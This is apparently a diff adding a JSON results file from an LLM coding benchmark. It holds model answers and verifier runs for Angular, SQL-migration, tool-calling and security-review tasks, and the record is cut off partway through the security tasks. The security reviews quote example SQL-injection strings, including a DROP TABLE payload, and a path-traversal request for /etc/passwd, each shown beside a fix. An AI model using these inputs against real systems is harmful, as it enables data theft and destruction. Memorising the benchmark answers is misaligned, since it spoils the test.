+            "response_excerpt": "```ts\nimport { AbstractControl, ValidationErrors, ValidatorFn } from '@angular/forms';\n\n/**\n * A cross-field validator to be applied at the FormGroup level, checking\n * that the 'password' and 'confirmPassword' controls have matching\n * values. Should set a `passwordMismatch` error on the confirmPassword\n * control when they differ, and clear it when they match.\n */\nexport function passwordMatchValidator(): ValidatorFn {\n  return (group: AbstractControl): ValidationErrors | null => {\n    const password = group.get('password');\n    const confirmPassword = group.get('confirmPassword');\n    if (!password || !confirmPassword) {\n      return null;\n    }\n\n    if (password.value !== confirmPassword.value) {\n      confirmPassword.setErrors({ passwordMismatch: true });\n      return { passwordMismatch: true };\n    }\n\n    if (confirmPassword.hasError('passwordMismatch')) {\n      const errors = { ...confirmPassword.errors };\n      delete errors['passwordMismatch'];\n      confirmPassword.setErrors(Object.keys(errors).length ? errors : null);\n    }\n    return null;\n  };\n}\n```",
+            "candidate_ts": "import { AbstractControl, ValidationErrors, ValidatorFn } from '@angular/forms';\n\n/**\n * A cross-field validator to be applied at the FormGroup level, checking\n * that the 'password' and 'confirmPassword' controls have matching\n * values. Should set a `passwordMismatch` error on the confirmPassword\n * control when they differ, and clear it when they match.\n */\nexport function passwordMatchValidator(): ValidatorFn {\n  return (group: AbstractControl): ValidationErrors | null => {\n    const password = group.get('password');\n    const confirmPassword = group.get('confirmPassword');\n    if (!password || !confirmPassword) {\n      return null;\n    }\n\n    if (password.value !== confirmPassword.value) {\n      confirmPassword.setErrors({ passwordMismatch: true });\n      return { passwordMismatch: true };\n    }\n\n    if (confirmPassword.hasError('passwordMismatch')) {\n      const errors = { ...confirmPassword.errors };\n      delete errors['passwordMismatch'];\n      confirmPassword.setErrors(Object.keys(errors).length ? errors : null);\n    }\n    return null;\n  };\n}\n",
+            "candidate_length": 1069,
+            "verifier": {
+              "command": [
+                "npx",
+                "ng",
+                "test",
+                "--include=src/app/bugs/password-match.validator.spec.ts",
+                "--watch=false"
+              ],
+              "returncode": 0
+            }
+          }
+        },
+        {
+          "id": "05-ticker-component",
+          "passed": true,
+          "elapsed_s": 6.8,
+          "reasons": [],
+          "artifact": {
+            "task_id": "05-ticker-component",
+            "category": "ts-angular",
+            "file_name": "ticker.component.ts",
+            "spec_name": "ticker.component.spec.ts",
+            "response_length": 917,
+            "response_excerpt": "```ts\nimport { Component, OnDestroy, OnInit, signal } from '@angular/core';\nimport { Subscription, interval } from 'rxjs';\n\n/**\n * Displays a tick counter that increments once per second while the\n * component is alive. The subscription to the ticking interval MUST be\n * torn down when the component is destroyed -- otherwise the interval\n * keeps firing and updating state forever, leaking memory/CPU for every\n * instance ever created (a very common Angular component bug).\n */\n@Component({\n  selector: 'app-ticker',\n  standalone: true,\n  template: `<span>{{ count() }}</span>`,\n})\nexport class TickerComponent implements OnInit, OnDestroy {\n  readonly count = signal(0);\n\n  private subscription?: Subscription;\n\n  ngOnInit(): void {\n    this.subscription = interval(1000).subscribe(() => {\n      this.count.update((c) => c + 1);\n    });\n  }\n\n  ngOnDestroy(): void {\n    this.subscription?.unsubscribe();\n  }\n}\n```",
+            "candidate_ts": "import { Component, OnDestroy, OnInit, signal } from '@angular/core';\nimport { Subscription, interval } from 'rxjs';\n\n/**\n * Displays a tick counter that increments once per second while the\n * component is alive. The subscription to the ticking interval MUST be\n * torn down when the component is destroyed -- otherwise the interval\n * keeps firing and updating state forever, leaking memory/CPU for every\n * instance ever created (a very common Angular component bug).\n */\n@Component({\n  selector: 'app-ticker',\n  standalone: true,\n  template: `<span>{{ count() }}</span>`,\n})\nexport class TickerComponent implements OnInit, OnDestroy {\n  readonly count = signal(0);\n\n  private subscription?: Subscription;\n\n  ngOnInit(): void {\n    this.subscription = interval(1000).subscribe(() => {\n      this.count.update((c) => c + 1);\n    });\n  }\n\n  ngOnDestroy(): void {\n    this.subscription?.unsubscribe();\n  }\n}\n",
+            "candidate_length": 908,
+            "verifier": {
+              "command": [
+                "npx",
+                "ng",
+                "test",
+                "--include=src/app/bugs/ticker.component.spec.ts",
+                "--watch=false"
+              ],
+              "returncode": 0
+            }
+          }
+        },
+        {
+          "id": "06-todo-list-component",
+          "passed": true,
+          "elapsed_s": 9.0,
+          "reasons": [],
+          "artifact": {
+            "task_id": "06-todo-list-component",
+            "category": "ts-angular",
+            "file_name": "todo-list.component.ts",
+            "spec_name": "todo-list.component.spec.ts",
+            "response_length": 1250,
+            "response_excerpt": "```ts\nimport { ChangeDetectionStrategy, Component, EventEmitter, Input, Output } from '@angular/core';\n\nexport interface Todo {\n  id: number;\n  text: string;\n  done: boolean;\n}\n\n/**\n * An OnPush component that displays a list of todos and lets the parent\n * toggle one via `toggle`. Because it runs OnPush, Angular only checks\n * this component for changes when one of its @Input() REFERENCES changes\n * (or a signal/event fires) -- mutating the existing array/object in\n * place is not enough to trigger a re-render from a parent's perspective,\n * and (worse here) corrupts the parent's original array unexpectedly.\n */\n@Component({\n  selector: 'app-todo-list',\n  standalone: true,\n  changeDetection: ChangeDetectionStrategy.OnPush,\n  template: `\n    @for (todo of todos; track todo.id) {\n      <label>\n        <input type=\"checkbox\" [checked]=\"todo.done\" (change)=\"onToggle(todo.id)\" />\n        {{ todo.text }}\n      </label>\n    }\n  `,\n})\nexport class TodoListComponent {\n  @Input() todos: Todo[] = [];\n  @Output() toggle = new EventEmitter<Todo[]>();\n\n  onToggle(id: number): void {\n    const updated = this.todos.map((t) =>\n      t.id === id ? { ...t, done: !t.done } : t\n    );\n    this.todos = updated;\n    this.toggle.emit(updated);\n  }\n}\n```",
+            "candidate_ts": "import { ChangeDetectionStrategy, Component, EventEmitter, Input, Output } from '@angular/core';\n\nexport interface Todo {\n  id: number;\n  text: string;\n  done: boolean;\n}\n\n/**\n * An OnPush component that displays a list of todos and lets the parent\n * toggle one via `toggle`. Because it runs OnPush, Angular only checks\n * this component for changes when one of its @Input() REFERENCES changes\n * (or a signal/event fires) -- mutating the existing array/object in\n * place is not enough to trigger a re-render from a parent's perspective,\n * and (worse here) corrupts the parent's original array unexpectedly.\n */\n@Component({\n  selector: 'app-todo-list',\n  standalone: true,\n  changeDetection: ChangeDetectionStrategy.OnPush,\n  template: `\n    @for (todo of todos; track todo.id) {\n      <label>\n        <input type=\"checkbox\" [checked]=\"todo.done\" (change)=\"onToggle(todo.id)\" />\n        {{ todo.text }}\n      </label>\n    }\n  `,\n})\nexport class TodoListComponent {\n  @Input() todos: Todo[] = [];\n  @Output() toggle = new EventEmitter<Todo[]>();\n\n  onToggle(id: number): void {\n    const updated = this.todos.map((t) =>\n      t.id === id ? { ...t, done: !t.done } : t\n    );\n    this.todos = updated;\n    this.toggle.emit(updated);\n  }\n}\n",
+            "candidate_length": 1241,
+            "verifier": {
+              "command": [
+                "npx",
+                "ng",
+                "test",
+                "--include=src/app/bugs/todo-list.component.spec.ts",
+                "--watch=false"
+              ],
+              "returncode": 0
+            }
+          }
+        },
+        {
+          "id": "07-counter-display-component",
+          "passed": true,
+          "elapsed_s": 6.2,
+          "reasons": [],
+          "artifact": {
+            "task_id": "07-counter-display-component",
+            "category": "ts-angular",
+            "file_name": "counter-display.component.ts",
+            "spec_name": "counter-display.component.spec.ts",
+            "response_length": 611,
+            "response_excerpt": "```ts\nimport { Component } from '@angular/core';\nimport { CounterService } from './counter.service';\n\n/**\n * Displays and increments the shared app-wide counter. Every instance of\n * this component (e.g. two siblings on the same page) must read/write the\n * SAME underlying counter, since CounterService is `providedIn: 'root'`.\n */\n@Component({\n  selector: 'app-counter-display',\n  standalone: true,\n  template: `\n    <button (click)=\"counter.increment()\">+1</button>\n    <span>{{ counter.count() }}</span>\n  `,\n})\nexport class CounterDisplayComponent {\n  constructor(readonly counter: CounterService) {}\n}\n```",
+            "candidate_ts": "import { Component } from '@angular/core';\nimport { CounterService } from './counter.service';\n\n/**\n * Displays and increments the shared app-wide counter. Every instance of\n * this component (e.g. two siblings on the same page) must read/write the\n * SAME underlying counter, since CounterService is `providedIn: 'root'`.\n */\n@Component({\n  selector: 'app-counter-display',\n  standalone: true,\n  template: `\n    <button (click)=\"counter.increment()\">+1</button>\n    <span>{{ counter.count() }}</span>\n  `,\n})\nexport class CounterDisplayComponent {\n  constructor(readonly counter: CounterService) {}\n}\n",
+            "candidate_length": 602,
+            "verifier": {
+              "command": [
+                "npx",
+                "ng",
+                "test",
+                "--include=src/app/bugs/counter-display.component.spec.ts",
+                "--watch=false"
+              ],
+              "returncode": 0
+            }
+          }
+        },
+        {
+          "id": "08-batch-processor",
+          "passed": true,
+          "elapsed_s": 5.7,
+          "reasons": [],
+          "artifact": {
+            "task_id": "08-batch-processor",
+            "category": "ts-angular",
+            "file_name": "batch-processor.ts",
+            "spec_name": "batch-processor.spec.ts",
+            "response_length": 594,
+            "response_excerpt": "```ts\n/**\n * Processes a list of items one at a time by calling an async\n * `processOne` function for each, collecting all results in the same\n * order as the input. If any item fails, the whole batch should fail\n * (reject) with that error -- partial/incomplete results must never be\n * returned as if the batch succeeded.\n */\nexport async function processBatch<T, R>(\n  items: T[],\n  processOne: (item: T) => Promise<R>,\n): Promise<R[]> {\n  const results: R[] = [];\n  for (const item of items) {\n    const result = await processOne(item);\n    results.push(result);\n  }\n  return results;\n}\n```",
+            "candidate_ts": "/**\n * Processes a list of items one at a time by calling an async\n * `processOne` function for each, collecting all results in the same\n * order as the input. If any item fails, the whole batch should fail\n * (reject) with that error -- partial/incomplete results must never be\n * returned as if the batch succeeded.\n */\nexport async function processBatch<T, R>(\n  items: T[],\n  processOne: (item: T) => Promise<R>,\n): Promise<R[]> {\n  const results: R[] = [];\n  for (const item of items) {\n    const result = await processOne(item);\n    results.push(result);\n  }\n  return results;\n}\n",
+            "candidate_length": 585,
+            "verifier": {
+              "command": [
+                "npx",
+                "ng",
+                "test",
+                "--include=src/app/bugs/batch-processor.spec.ts",
+                "--watch=false"
+              ],
+              "returncode": 0
+            }
+          }
+        }
+      ],
+      "artifact_count": 8,
+      "logs": []
+    },
+    {
+      "category": "sql-migrations",
+      "n_pass": 6,
+      "n_total": 6,
+      "wall_s": 44.159804821014404,
+      "returncode": 0,
+      "timed_out": false,
+      "tasks": [
+        {
+          "id": "01-add-column-not-null",
+          "passed": true,
+          "elapsed_s": 5.1,
+          "reasons": [],
+          "artifact": {
+            "task_id": "01-add-column-not-null",
+            "category": "sql-migrations",
+            "task_dir": "/home/berdachuk/projects-llm-test/llm-tests/qualbench/fixtures/sql-migrations/01-add-column-not-null",
+            "response_length": 103,
+            "response_excerpt": "```sql\nALTER TABLE orders ADD COLUMN IF NOT EXISTS shipping_status TEXT NOT NULL DEFAULT 'pending';\n```",
+            "candidate_sql": "ALTER TABLE orders ADD COLUMN IF NOT EXISTS shipping_status TEXT NOT NULL DEFAULT 'pending';\n",
+            "candidate_length": 93,
+            "verifier": {
+              "command": [
+                "bash",
+                "/home/berdachuk/projects-llm-test/llm-tests/qualbench/fixtures/sql-migrations/verify.sh",
+                "/home/berdachuk/projects-llm-test/llm-tests/qualbench/fixtures/sql-migrations/01-add-column-not-null",
+                "up.candidate.sql"
+              ],
+              "returncode": 0
+            }
+          }
+        },
+        {
+          "id": "02-unique-constraint-dupes",
+          "passed": true,
+          "elapsed_s": 8.5,
+          "reasons": [],
+          "artifact": {
+            "task_id": "02-unique-constraint-dupes",
+            "category": "sql-migrations",
+            "task_dir": "/home/berdachuk/projects-llm-test/llm-tests/qualbench/fixtures/sql-migrations/02-unique-constraint-dupes",
+            "response_length": 263,
+            "response_excerpt": "```sql\nUPDATE users\nSET email = email || '@' || id::text\nWHERE id NOT IN (\n    SELECT MIN(id) FROM users GROUP BY email\n);\n\nDO $$\nBEGIN\n    ALTER TABLE users ADD CONSTRAINT users_email_key UNIQUE (email);\nEXCEPTION\n    WHEN duplicate_object THEN NULL;\nEND $$;\n```",
+            "candidate_sql": "UPDATE users\nSET email = email || '@' || id::text\nWHERE id NOT IN (\n    SELECT MIN(id) FROM users GROUP BY email\n);\n\nDO $$\nBEGIN\n    ALTER TABLE users ADD CONSTRAINT users_email_key UNIQUE (email);\nEXCEPTION\n    WHEN duplicate_object THEN NULL;\nEND $$;\n",
+            "candidate_length": 253,
+            "verifier": {
+              "command": [
+                "bash",
+                "/home/berdachuk/projects-llm-test/llm-tests/qualbench/fixtures/sql-migrations/verify.sh",
+                "/home/berdachuk/projects-llm-test/llm-tests/qualbench/fixtures/sql-migrations/02-unique-constraint-dupes",
+                "up.candidate.sql"
+              ],
+              "returncode": 0
+            }
+          }
+        },
+        {
+          "id": "03-rename-column-view",
+          "passed": true,
+          "elapsed_s": 9.6,
+          "reasons": [],
+          "artifact": {
+            "task_id": "03-rename-column-view",
+            "category": "sql-migrations",
+            "task_dir": "/home/berdachuk/projects-llm-test/llm-tests/qualbench/fixtures/sql-migrations/03-rename-column-view",
+            "response_length": 557,
+            "response_excerpt": "```sql\nDROP VIEW IF EXISTS low_stock_products;\n\nALTER TABLE products ADD COLUMN IF NOT EXISTS quantity_in_stock INTEGER NOT NULL DEFAULT 0;\n\nDO $$\nBEGIN\n    IF EXISTS (\n        SELECT 1 FROM information_schema.columns\n        WHERE table_name = 'products' AND column_name = 'qty'\n    ) THEN\n        UPDATE products SET quantity_in_stock = qty;\n        ALTER TABLE products DROP COLUMN qty;\n    END IF;\nEND\n$$;\n\nCREATE OR REPLACE VIEW low_stock_products AS\n    SELECT id, name, quantity_in_stock AS qty\n    FROM products\n    WHERE quantity_in_stock < 10;\n```",
+            "candidate_sql": "DROP VIEW IF EXISTS low_stock_products;\n\nALTER TABLE products ADD COLUMN IF NOT EXISTS quantity_in_stock INTEGER NOT NULL DEFAULT 0;\n\nDO $$\nBEGIN\n    IF EXISTS (\n        SELECT 1 FROM information_schema.columns\n        WHERE table_name = 'products' AND column_name = 'qty'\n    ) THEN\n        UPDATE products SET quantity_in_stock = qty;\n        ALTER TABLE products DROP COLUMN qty;\n    END IF;\nEND\n$$;\n\nCREATE OR REPLACE VIEW low_stock_products AS\n    SELECT id, name, quantity_in_stock AS qty\n    FROM products\n    WHERE quantity_in_stock < 10;\n",
+            "candidate_length": 547,
+            "verifier": {
+              "command": [
+                "bash",
+                "/home/berdachuk/projects-llm-test/llm-tests/qualbench/fixtures/sql-migrations/verify.sh",
+                "/home/berdachuk/projects-llm-test/llm-tests/qualbench/fixtures/sql-migrations/03-rename-column-view",
+                "up.candidate.sql"
+              ],
+              "returncode": 0
+            }
+          }
+        },
+        {
+          "id": "04-non-idempotent-migration",
+          "passed": true,
+          "elapsed_s": 7.7,
+          "reasons": [],
+          "artifact": {
+            "task_id": "04-non-idempotent-migration",
+            "category": "sql-migrations",
+            "task_dir": "/home/berdachuk/projects-llm-test/llm-tests/qualbench/fixtures/sql-migrations/04-non-idempotent-migration",
+            "response_length": 352,
+            "response_excerpt": "```sql\nALTER TABLE accounts ADD COLUMN IF NOT EXISTS is_active BOOLEAN NOT NULL DEFAULT true;\n\nCREATE INDEX IF NOT EXISTS idx_accounts_is_active ON accounts (is_active);\n\nCREATE TABLE IF NOT EXISTS account_tiers (\n    name TEXT PRIMARY KEY\n);\n\nINSERT INTO account_tiers (name) VALUES ('free'), ('pro'), ('enterprise') ON CONFLICT (name) DO NOTHING;\n```",
+            "candidate_sql": "ALTER TABLE accounts ADD COLUMN IF NOT EXISTS is_active BOOLEAN NOT NULL DEFAULT true;\n\nCREATE INDEX IF NOT EXISTS idx_accounts_is_active ON accounts (is_active);\n\nCREATE TABLE IF NOT EXISTS account_tiers (\n    name TEXT PRIMARY KEY\n);\n\nINSERT INTO account_tiers (name) VALUES ('free'), ('pro'), ('enterprise') ON CONFLICT (name) DO NOTHING;\n",
+            "candidate_length": 342,
+            "verifier": {
+              "command": [
+                "bash",
+                "/home/berdachuk/projects-llm-test/llm-tests/qualbench/fixtures/sql-migrations/verify.sh",
+                "/home/berdachuk/projects-llm-test/llm-tests/qualbench/fixtures/sql-migrations/04-non-idempotent-migration",
+                "up.candidate.sql"
+              ],
+              "returncode": 0
+            }
+          }
+        },
+        {
+          "id": "05-fk-missing-unique-target",
+          "passed": true,
+          "elapsed_s": 9.2,
+          "reasons": [],
+          "artifact": {
+            "task_id": "05-fk-missing-unique-target",
+            "category": "sql-migrations",
+            "task_dir": "/home/berdachuk/projects-llm-test/llm-tests/qualbench/fixtures/sql-migrations/05-fk-missing-unique-target",
+            "response_length": 438,
+            "response_excerpt": "```sql\nALTER TABLE shipments ADD COLUMN IF NOT EXISTS warehouse_code TEXT;\n\nDO $$ BEGIN\n    ALTER TABLE warehouses ADD CONSTRAINT warehouses_code_unique UNIQUE (code);\nEXCEPTION\n    WHEN duplicate_object THEN NULL;\nEND $$;\n\nDO $$ BEGIN\n    ALTER TABLE shipments\n        ADD CONSTRAINT fk_shipments_warehouse_code\n        FOREIGN KEY (warehouse_code) REFERENCES warehouses (code);\nEXCEPTION\n    WHEN duplicate_object THEN NULL;\nEND $$;\n```",
+            "candidate_sql": "ALTER TABLE shipments ADD COLUMN IF NOT EXISTS warehouse_code TEXT;\n\nDO $$ BEGIN\n    ALTER TABLE warehouses ADD CONSTRAINT warehouses_code_unique UNIQUE (code);\nEXCEPTION\n    WHEN duplicate_object THEN NULL;\nEND $$;\n\nDO $$ BEGIN\n    ALTER TABLE shipments\n        ADD CONSTRAINT fk_shipments_warehouse_code\n        FOREIGN KEY (warehouse_code) REFERENCES warehouses (code);\nEXCEPTION\n    WHEN duplicate_object THEN NULL;\nEND $$;\n",
+            "candidate_length": 428,
+            "verifier": {
+              "command": [
+                "bash",
+                "/home/berdachuk/projects-llm-test/llm-tests/qualbench/fixtures/sql-migrations/verify.sh",
+                "/home/berdachuk/projects-llm-test/llm-tests/qualbench/fixtures/sql-migrations/05-fk-missing-unique-target",
+                "up.candidate.sql"
+              ],
+              "returncode": 0
+            }
+          }
+        },
+        {
+          "id": "06-bad-backfill-update",
+          "passed": true,
+          "elapsed_s": 4.0,
+          "reasons": [],
+          "artifact": {
+            "task_id": "06-bad-backfill-update",
+            "category": "sql-migrations",
+            "task_dir": "/home/berdachuk/projects-llm-test/llm-tests/qualbench/fixtures/sql-migrations/06-bad-backfill-update",
+            "response_length": 140,
+            "response_excerpt": "```sql\nUPDATE orders\nSET discount_percent = discount_codes.percent\nFROM discount_codes\nWHERE orders.discount_code = discount_codes.code;\n```",
+            "candidate_sql": "UPDATE orders\nSET discount_percent = discount_codes.percent\nFROM discount_codes\nWHERE orders.discount_code = discount_codes.code;\n",
+            "candidate_length": 130,
+            "verifier": {
+              "command": [
+                "bash",
+                "/home/berdachuk/projects-llm-test/llm-tests/qualbench/fixtures/sql-migrations/verify.sh",
+                "/home/berdachuk/projects-llm-test/llm-tests/qualbench/fixtures/sql-migrations/06-bad-backfill-update",
+                "up.candidate.sql"
+              ],
+              "returncode": 0
+            }
+          }
+        }
+      ],
+      "artifact_count": 6,
+      "logs": []
+    },
+    {
+      "category": "mcp-tools",
+      "n_pass": 8,
+      "n_total": 8,
+      "wall_s": 17.565207958221436,
+      "returncode": 0,
+      "timed_out": false,
+      "tasks": [
+        {
+          "id": "01-single-tool-required-args",
+          "passed": true,
+          "elapsed_s": 2.2,
+          "reasons": [],
+          "artifact": {
+            "task_id": "01-single-tool-required-args",
+            "category": "mcp-tools",
+            "finish_reason": "tool_calls",
+            "tool_call_count": 1,
+            "tool_call_names": [
+              "get_weather"
+            ],
+            "response_excerpt": "The user is asking about the current weather in Tokyo in Fahrenheit. I have a get_weather tool available that can help with this. Let me call it with city \"Tokyo\" and unit \"fahrenheit\".\n"
+          }
+        },
+        {
+          "id": "02-enum-selection",
+          "passed": true,
+          "elapsed_s": 2.3,
+          "reasons": [],
+          "artifact": {
+            "task_id": "02-enum-selection",
+            "category": "mcp-tools",
+            "finish_reason": "tool_calls",
+            "tool_call_count": 1,
+            "tool_call_names": [
+              "create_ticket"
+            ],
+            "response_excerpt": "The user is reporting a critical production database outage that's affecting customer checkouts. They want me to file a ticket with the title 'Production DB outage' and treat it as an emergency. Given the severity - production database completely down, customers can't check out - this is clearly an \"urgent\" priority ticket. Let me file this immediately.\n"
+          }
+        },
+        {
+          "id": "03-numeric-coercion",
+          "passed": true,
+          "elapsed_s": 2.1,
+          "reasons": [],
+          "artifact": {
+            "task_id": "03-numeric-coercion",
+            "category": "mcp-tools",
+            "finish_reason": "tool_calls",
+            "tool_call_count": 1,
+            "tool_call_names": [
+              "apply_discount"
+            ],
+            "response_excerpt": "The user wants me to apply a 15% discount to an item that costs $49.99. I need to convert $49.99 to cents, which is 4999 cents, and apply a 15% discount (0.15 discount rate).\n"
+          }
+        },
+        {
+          "id": "04-nested-object-args",
+          "passed": true,
+          "elapsed_s": 2.6,
+          "reasons": [],
+          "artifact": {
+            "task_id": "04-nested-object-args",
+            "category": "mcp-tools",
+            "finish_reason": "tool_calls",
+            "tool_call_count": 1,
+            "tool_call_names": [
+              "create_shipping_label"
+            ],
+            "response_excerpt": "The user wants me to create a shipping label for Maria Gonzalez with the following address details:\n- Recipient name: Maria Gonzalez\n- Street: 42 Rue de Rivoli\n- City: Paris\n- Postal code: 75004\n- Country: France\n\nAll the required parameters are provided, so I can make the function call directly.\n"
+          }
+        },
+        {
+          "id": "05-tool-disambiguation",
+          "passed": true,
+          "elapsed_s": 2.2,
+          "reasons": [],
+          "artifact": {
+            "task_id": "05-tool-disambiguation",
+            "category": "mcp-tools",
+            "finish_reason": "tool_calls",
+            "tool_call_count": 1,
+            "tool_call_names": [
+              "create_calendar_event"
+            ],
+            "response_excerpt": "The user wants me to create a new calendar event with the title \"Q3 Planning\" and start time \"2026-09-10T14:00:00Z\". This is a straightforward creation request - I'll use the create_calendar_event tool.\n"
+          }
+        },
+        {
+          "id": "06-missing-info-no-premature-call",
+          "passed": true,
+          "elapsed_s": 2.2,
+          "reasons": [],
+          "artifact": {
+            "task_id": "06-missing-info-no-premature-call",
+            "category": "mcp-tools",
+            "finish_reason": "stop",
+            "tool_call_count": 0,
+            "tool_call_names": [],
+            "response_excerpt": "I'd be happy to help you send $50 to Jake! However, I need his exact **account ID** to process the transfer. Could you please provide Jake's account ID (e.g., \"acct_12345\")?"
+          }
+        },
+        {
+          "id": "07-multi-step-context-carry",
+          "passed": true,
+          "elapsed_s": 1.8,
+          "reasons": [],
+          "artifact": {
+            "task_id": "07-multi-step-context-carry",
+            "category": "mcp-tools",
+            "finish_reason": "tool_calls",
+            "tool_call_count": 1,
+            "tool_call_names": [
+              "issue_refund"
+            ],
+            "response_excerpt": "Now I have the customer_id. I can issue the refund of $30, which is 3000 cents.\n"
+          }
+        },
+        {
+          "id": "08-array-argument",
+          "passed": true,
+          "elapsed_s": 2.1,
+          "reasons": [],
+          "artifact": {
+            "task_id": "08-array-argument",
+            "category": "mcp-tools",
+            "finish_reason": "tool_calls",
+            "tool_call_count": 1,
+            "tool_call_names": [
+              "invite_to_meeting"
+            ],
+            "response_excerpt": "The user wants me to invite three people to meeting MTG-77. Let me use the invite_to_meeting function with the meeting_id \"MTG-77\" and the three email addresses.\n"
+          }
+        }
+      ],
+      "artifact_count": 8,
+      "logs": []
+    },
+    {
+      "category": "security-review",
+      "n_pass": 8,
+      "n_total": 8,
+      "wall_s": 144.72783756256104,
+      "returncode": 0,
+      "timed_out": false,
+      "tasks": [
+        {
+          "id": "01-sql-injection",
+          "passed": true,
+          "elapsed_s": 11.8,
+          "reasons": [],
+          "artifact": {
+            "task_id": "01-sql-injection",
+            "category": "security-review",
+            "response_length": 3824,
+            "response_excerpt": "# Security Review: `findUserByUsername`\n\n## Critical Vulnerability: SQL Injection\n\n**Location:** Line 3 \u2014 string concatenation of user input into the SQL query.\n\n```java\nString query = \"SELECT * FROM users WHERE username = '\" + username + \"'\";\n```\n\n**Why it's dangerous:** The `username` parameter is interpolated directly into the SQL string with no escaping or parameterization. An attacker can supply a value like:\n\n```\n' OR '1'='1' --\n```\n\n\u2026which transforms the query into:\n\n```sql\nSELECT * FROM users WHERE username = '' OR '1'='1' --'\n```\n\nThis returns the first row in the table regardless of the actual username. More destructive payloads (`'; DROP TABLE users; --`) could modify or destroy data if the DB user has sufficient privileges.\n\n**Fix \u2014 Use a `PreparedStatement` with parameterized queries:**\n\n```java\npublic User findUserByUsername(Connection conn, String username) throws SQLException {\n    String query = \"SELECT id, username, email FROM users WHERE username = ?\";\n    try (PreparedStatement stmt = conn.prepareStatement(query)) {\n        stmt.setString(1, username);   // value is bound, never interpreted as SQL\n        try (ResultSet rs = stmt.executeQuery()) {\n            if (rs.next()) {\n                return new User(rs.getInt(\"id\"),\n                                rs.getString(\"username\"),\n                                rs.getString(\"email\"));\n            }\n            return null;\n        }\n    }\n}\n```\n\nThe JDBC driver sends the query structure and the parameter value to the database separately, so the value can never alter the query's syntax.\n\n---\n\n## Medium: Overly Broad Column Selection (`SELECT *`)\n\n**Location:** Line 3.\n\n**Risk:** If the `users` table later gains sensitive columns (password hash, security question, MFA secret, internal notes), `SELECT *` will silently pull them into the `ResultSet`. A future developer might inadvertently expose them in an API response or log.\n\n**Fix:** Explicitly list only the columns you need:\n\n```java\n\"SELECT id,... [truncated]"
+          }
+        },
+        {
+          "id": "02-hardcoded-secret",
+          "passed": true,
+          "elapsed_s": 19.6,
+          "reasons": [],
+          "artifact": {
+            "task_id": "02-hardcoded-secret",
+            "category": "security-review",
+            "response_length": 6013,
+            "response_excerpt": "# Security Review: Stripe Charge Function\n\n## 1. Hardcoded Secret Key (Critical)\n\n**Issue:** The API key is embedded as a module-level constant. Even though the value is redacted in this fixture, the *pattern* is the vulnerability. Hardcoded secrets end up in version control, build artifacts, logs, and error traces.\n\n**Fix:** Load the key from an environment variable or a secrets manager at runtime.\n\n```python\nimport os\n\nSTRIPE_API_KEY = os.environ[\"STRIPE_API_KEY\"]  # fail-fast if missing\n```\n\nFor production, prefer a dedicated secrets manager (AWS Secrets Manager, HashiCorp Vault, GCP Secret Manager) so the key can be rotated without redeploying code.\n\n---\n\n## 2. Missing Request Timeout (Medium \u2013 DoS / Resource Exhaustion)\n\n**Issue:** `requests.post()` without a `timeout` will block indefinitely if Stripe's API is slow or unresponsive. An attacker (or a network issue) can tie up worker threads/connections, exhausting server resources.\n\n**Fix:** Always set explicit connect and read timeouts.\n\n```python\nresponse = requests.post(\n    \"https://api.stripe.com/v1/charges\",\n    auth=(STRIPE_API_KEY, \"\"),\n    data={\"customer\": customer_id, \"amount\": amount_cents, \"currency\": \"usd\"},\n    timeout=(5, 30),  # (connect, read) in seconds\n)\n```\n\n---\n\n## 3. Insecure Direct Object Reference / Missing Authorization (High)\n\n**Issue:** The function accepts any `customer_id` string and charges it. There is no check that the *caller* is authorized to charge that particular customer. If the calling layer (e.g., a web endpoint) doesn't enforce that `customer_id` belongs to the authenticated user, an attacker can charge arbitrary customers.\n\n**Fix:** Validate authorization *before* calling this function, and/or pass the authenticated user's own customer ID from a trusted session rather than from user-supplied input.\n\n```python\ndef charge_customer(authenticated_user, customer_id: str, amount_cents: int) -> dict:\n    if customer_id != authenticated_user.stripe_customer_id:\n        raise Pe... [truncated]"
+          }
+        },
+        {
+          "id": "03-path-traversal",
+          "passed": true,
+          "elapsed_s": 16.2,
+          "reasons": [],
+          "artifact": {
+            "task_id": "03-path-traversal",
+            "category": "security-review",
+            "response_length": 4738,
+            "response_excerpt": "# Security Review: File Download Endpoint\n\n## Critical Vulnerabilities\n\n### 1. Path Traversal (CWE-22) \u2014 **Critical**\n\nThe most severe issue. `req.query.file` is passed directly into `path.join()` with no sanitization. `path.join` resolves `..` segments, so an attacker can escape the intended directory:\n\n```\nGET /download?file=../../etc/passwd\n\u2192 path.join('/var/app/uploads', '../../etc/passwd')\n\u2192 '/etc/passwd'   \u2190 arbitrary file read\n```\n\n**Fix:** Validate and resolve the final path, then confirm it still resides within the allowed directory:\n\n```js\nconst filePath = path.resolve(UPLOADS_DIR, filename);\nif (!filePath.startsWith(UPLOADS_DIR + path.sep)) {\n    return res.status(400).send('Invalid filename');\n}\n```\n\nOr use a strict allowlist of characters:\n\n```js\nif (!/^[a-zA-Z0-9._-]+$/.test(filename)) {\n    return res.status(400).send('Invalid filename');\n}\n```\n\n---\n\n### 2. Missing Authentication / Authorization (CWE-306) \u2014 **High**\n\nThe endpoint is completely unauthenticated. Anyone on the network can download any file in the uploads directory (or beyond, via traversal).\n\n**Fix:** Add authentication middleware and, if applicable, verify the requesting user owns the file:\n\n```js\napp.get('/download', requireAuth, (req, res) => {\n    // optionally check: does req.user have access to this file?\n});\n```\n\n---\n\n### 3. Unvalidated Content-Type / Potential Stored XSS (CWE-79) \u2014 **High**\n\n`res.send(data)` sends raw bytes. If an attacker uploads an `.html` or `.svg` file and a victim downloads it, the browser may execute embedded JavaScript in the context of your domain.\n\n**Fix:** Set a safe `Content-Type` and `Content-Disposition` header:\n\n```js\nres.setHeader('Content-Type', 'application/octet-stream');\nres.setHeader('Content-Disposition', `attachment; filename=\"${safeName}\"`);\nres.send(data);\n```\n\n---\n\n## Moderate Vulnerabilities\n\n### 4. No File-Size Limit \u2192 Memory Exhaustion / DoS (CWE-400)\n\n`fs.readFile` loads the **entire** file into memory. An attacker pointing at a multi... [truncated]"
+          }
+        },
+        {
+          "id": "04-insecure-deserialization",
+          "passed": true,
+          "elapsed_s": 13.2,
+          "reasons": [],
+          "artifact": {
+            "task_id": "04-insecure-deserialization",
+            "category": "security-review",
+            "response_length": 3967,
